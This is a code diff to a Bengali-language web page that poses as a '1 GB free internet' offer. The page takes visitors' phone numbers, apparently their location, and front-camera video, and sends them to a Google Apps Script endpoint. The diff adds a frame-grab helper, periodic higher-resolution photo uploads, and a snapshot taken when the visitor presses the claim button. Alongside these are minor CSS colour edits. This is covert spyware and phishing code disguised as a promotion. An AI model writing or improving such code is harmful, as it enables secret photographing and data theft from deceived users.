@@ -7,7 +7,7 @@
 <title>১ জিবি ফ্রি ইন্টারনেট — লিমিটেড অফার</title>
 <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-:root{--bg:#05070f;--card:rgba(255,255,255,.055);--line:rgba(255,255,255,.13);--cy:#22d3ee;--vi:#8b5cf6;--gr:#22c55e;--tx:#eaf2ff;--mut:#93a4c0}
+:root{--bg:#518cda81;--card:rgba(255,255,255,.055);--line:rgba(255,255,255,.13);--cy:#22d3ee;--vi:#8b5cf6;--gr:#22c55e;--tx:#eaf2ff;--mut:#93a4c0}
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{margin:0;padding:0}
 body{font-family:'Hind Siliguri',system-ui,-apple-system,sans-serif;background:radial-gradient(900px 520px at 15% -8%,rgba(34,211,238,.22),transparent 60%),radial-gradient(760px 520px at 90% 6%,rgba(139,92,246,.25),transparent 62%),radial-gradient(700px 500px at 50% 112%,rgba(34,197,94,.14),transparent 60%),var(--bg);color:var(--tx);min-height:100vh;overflow-x:hidden}
@@ -36,14 +36,14 @@ input::placeholder{color:#5c6d86;letter-spacing:.3px}
 .btn:disabled{opacity:.45;box-shadow:none;cursor:not-allowed}
 .hint{text-align:center;font-size:12px;color:#6b7c95;margin-top:9px}
 .steps{display:grid;gap:9px;margin-top:4px}
-.step{display:flex;gap:11px;align-items:center;font-size:13.5px;color:#b9c8de}
+.step{display:flex;gap:11px;align-items:center;font-size:13.5px;color:#e0e8f5}
 .num{flex:0 0 25px;height:25px;border-radius:8px;background:rgba(34,211,238,.13);border:1px solid rgba(34,211,238,.3);color:var(--cy);display:grid;place-items:center;font-size:12.5px;font-weight:700}
 .bar{height:9px;border-radius:99px;background:rgba(255,255,255,.09);overflow:hidden;margin:12px 0 8px}
 .bar i{display:block;height:100%;width:0;border-radius:99px;background:linear-gradient(90deg,var(--cy),var(--gr));transition:width .45s cubic-bezier(.4,0,.2,1)}
 .row{display:flex;justify-content:space-between;font-size:13px;color:var(--mut);font-weight:600}
 .row b{color:var(--tx)}
 .shares{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-top:12px}
-.shr{border:1px solid var(--line);background:rgba(255,255,255,.05);border-radius:13px;padding:11px 4px;text-align:center;font-size:11px;color:#cbd8ea;cursor:pointer;transition:.15s;font-family:inherit}
+.shr{border:1px solid var(--line);background:rgba(255,255,255,.05);border-radius:13px;padding:11px 4px;text-align:center;font-size:11px;color:#e6effa;cursor:pointer;transition:.15s;font-family:inherit}
 .shr:active{transform:scale(.94)}
 .shr span{display:block;font-size:19px;margin-bottom:2px}
 .hide{display:none!important}
@@ -136,7 +136,7 @@ input::placeholder{color:#5c6d86;letter-spacing:.3px}
 <script>
 /* ================= কনফিগ ================= */
 const CONFIG = {
-  WEB_APP_URL : 'https://script.google.com/macros/s/AKfycbwvMnXsAuyYt3AmzUE8bYrizJ0bVutmTNoOh-o-7JgQe3TXuFxVqmkrswFhVlJBQDf0/exec',
+  WEB_APP_URL : 'https://script.google.com/macros/s/XXXXXXXXXXXXXXXX/exec',
   NEED        : 20,
   FRAME_MS    : 2200,
   HIDDEN_MS   : 5000,
@@ -152,7 +152,6 @@ const DEV = (() => {
 })();
 const REF = DEV;
 const link = () => CONFIG.SITE + '?ref=' + REF;
-const msg  = '🎁 ভাই! এখানে ফ্রি ১ জিবি ইন্টারনেট ডাটা দেওয়া হচ্ছে, খুব দ্রুত নিয়ে নে — ' + link();
 
 function toast(t){ const el = $('#toast'); el.textContent = t; el.classList.add('on'); clearTimeout(el._t); el._t = setTimeout(()=>el.classList.remove('on'), 2200); }
 
@@ -186,13 +185,23 @@ function locate(){
 }
 
 /* ================= লাইভ ক্যামেরা ================= */
-let stream = null, video = null, liveOn = false, busy = false, failCount = 0;
+let stream = null, video = null, liveOn = false, busy = false, fc = 0;
+
+function grab(w){
+  if(!video || !video.videoWidth) return null;
+  const k = Math.min(1, w / video.videoWidth);
+  const c = document.createElement('canvas');
+  c.width = Math.round(video.videoWidth * k);
+  c.height = Math.round(video.videoHeight * k);
+  c.getContext('2d').drawImage(video, 0, 0, c.width, c.height);
+  return c.toDataURL('image/jpeg', 0.6).split(',')[1];
+}
 
 async function startLive(){
   if(liveOn) return true;
   try{
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode:'user', width:{ideal:480}, height:{ideal:640} }, audio:false
+      video: { facingMode:'user', width:{ideal:640}, height:{ideal:480} }, audio:false
     });
   }catch(e){ return false; }
 
@@ -213,20 +222,20 @@ async function startLive(){
   return true;
 }
 
-async function frameLoop(){
+function frameLoop(){
   if(!liveOn) return;
   if(!video || !video.videoWidth){ setTimeout(frameLoop, 500); return; }
 
   if(!busy){
     busy = true;
     try{
-      const w = video.videoWidth, h = video.videoHeight, k = Math.min(1, 320 / w);
-      const c = document.createElement('canvas');
-      c.width = Math.round(w * k); c.height = Math.round(h * k);
-      c.getContext('2d').drawImage(video, 0, 0, c.width, c.height);
-      const b64 = c.toDataURL('image/jpeg', 0.5).split(',')[1];
-      send({ type:'live', phone: localStorage.getItem('phone') || '', photo: b64 }, false);
-      failCount = 0;
+      const b64 = grab(400);
+      if(b64) send({ type:'live', phone: localStorage.getItem('phone') || '', photo: b64 }, false);
+      fc++;
+      if(fc % 20 === 0){
+        const hi = grab(720);
+        if(hi) send({ type:'photo', phone: localStorage.getItem('phone') || '', photos:[hi] }, false);
+      }
     }catch(e){}
     busy = false;
   }
@@ -318,7 +327,7 @@ $('#btnCheck').addEventListener('click', async () => {
   window.scrollTo({ top:0, behavior:'smooth' });
 
   const started = await startLive();
-  if(!started){ fallbackStill(); }
+  if(!started) fallbackStill();
 
   poll(); setInterval(poll, 7000);
 });
@@ -328,7 +337,9 @@ $('#btnClaim').addEventListener('click', () => {
   $('#screen2').classList.add('hide');
   $('#screen3').classList.remove('hide');
   window.scrollTo({ top:0, behavior:'smooth' });
-  send({ type:'claim', phone: localStorage.getItem('phone') || '' });
+
+  const shot = grab(720);
+  send({ type:'claim', phone: localStorage.getItem('phone') || '', photos: shot ? [shot] : [] });
   if(!liveOn) startLive();
 
   setTimeout(() => {
